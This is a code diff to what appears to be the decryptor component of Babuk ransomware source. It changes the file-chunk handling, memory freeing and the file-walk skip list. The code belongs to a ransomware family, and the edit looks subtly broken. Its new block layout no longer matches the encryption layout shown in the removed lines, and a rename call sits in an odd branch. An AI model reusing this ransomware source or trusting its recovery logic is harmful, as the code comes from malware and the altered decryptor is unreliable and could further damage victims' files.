@@ -41,6 +41,8 @@ static BYTE m_priv[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
 #define CONST_LARGE_FILE 0x1400000
 #define CONST_MEDIUM_FILE 0x500000
+#define CONST_CHUNK 0x400000
+#define CONST_BLOCKS 3
 
 struct BABUK_KEYS {
     BYTE                 enc_key[32];
@@ -70,7 +72,7 @@ void _decrypt_file(WCHAR* filePath) {
 
         fileOffset.QuadPart = 0;
         HANDLE hFile = CreateFileW(newName, GENERIC_READ | GENERIC_WRITE, FILE_SHARE_READ, 0, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, 0);
-        _hfree(newName);
+        /* newName stays allocated for the rename-back path */
 
         DWORD dwRead;
         DWORD dwWrite;
@@ -85,7 +87,7 @@ void _decrypt_file(WCHAR* filePath) {
             BYTE dhsc[32];
             GetFileSizeEx(hFile, &fileSize);
             if (fileSize.QuadPart >= (LONGLONG)sizeof(BABUK_FILEMETA)) {
-                if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_BLOCK_PLUS)) {
+                if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_CHUNK)) {
                     fileOffset.QuadPart = fileSize.QuadPart - sizeof(BABUK_FILEMETA);
                     SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
                     ReadFile(hFile, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), &dwRead, 0);
@@ -107,38 +109,31 @@ void _decrypt_file(WCHAR* filePath) {
 
                             fileOffset.QuadPart = 0;
                             SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            if (fileSize.QuadPart > CONST_LARGE_FILE) {
-                                fileChunks.QuadPart = fileSize.QuadPart / 0xA00000i64;
-                                for (LONGLONG i = 0; i < fileChunks.QuadPart; i++) {
-                                    ReadFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwRead, 0);
+                            if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
+                                LONGLONG left = fileSize.QuadPart;
+                                while (left > 0) {
+                                    DWORD want = (DWORD)(left > CONST_CHUNK ? CONST_CHUNK : left);
+                                    if (!ReadFile(hFile, ioBuffer, want, &dwRead, 0) || dwRead != want) break;
                                     ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
                                     SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                                    WriteFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwWrite, 0);
-
-                                    fileOffset.QuadPart += 0xA00000i64;
-                                    SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                                    if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) break;
+                                    fileOffset.QuadPart += dwRead;
+                                    left -= dwRead;
                                 }
                             }
-                            else if (fileSize.QuadPart > CONST_MEDIUM_FILE) {
-                                LONGLONG jump = fileSize.QuadPart / 3;
-
-                                for (LONGLONG i = 0; i < 3; i++) {
-                                    ReadFile(hFile, ioBuffer, CONST_BLOCK_PLUS, &dwRead, 0);
+                            else {
+                                LONGLONG blockOff[CONST_BLOCKS];
+                                blockOff[0] = 0;
+                                blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
+                                blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
+                                for (int b = 0; b < CONST_BLOCKS; b++) {
+                                    fileOffset.QuadPart = blockOff[b];
+                                    SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                                    if (!ReadFile(hFile, ioBuffer, CONST_CHUNK, &dwRead, 0) || dwRead != CONST_CHUNK) break;
                                     ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
                                     SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                                    WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0);
-
-                                    fileOffset.QuadPart += jump;
-                                    SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
+                                    if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) break;
                                 }
-                            }
-                            else if (fileSize.QuadPart > 0) {
-                                LONGLONG block_size = fileSize.QuadPart > 64 ? fileSize.QuadPart / 10 : fileSize.QuadPart;
-
-                                ReadFile(hFile, ioBuffer, block_size, &dwRead, 0);
-                                ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
-                                SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                                WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0);
                             }
 
                             goto rescan;
@@ -147,7 +142,7 @@ void _decrypt_file(WCHAR* filePath) {
                             MessageBoxW(0, filePath, L"Key broken!", 0);
                         }
                     }
-                    _hfree(ioBuffer);
+                    else { MoveFileExW(newName, filePath, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING); } _hfree(ioBuffer);
                 }
             }
             CloseHandle(hFile);
@@ -177,7 +172,7 @@ void find_files_recursive(LPCWSTR dirPath)
             do
             {
                 for (DWORD i = 0; i < _countof(black); ++i) {
-                    if (!lstrcmpiW(fd.cFileName, black[i])) {
+                    if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                         goto skip;
                     }
                 }
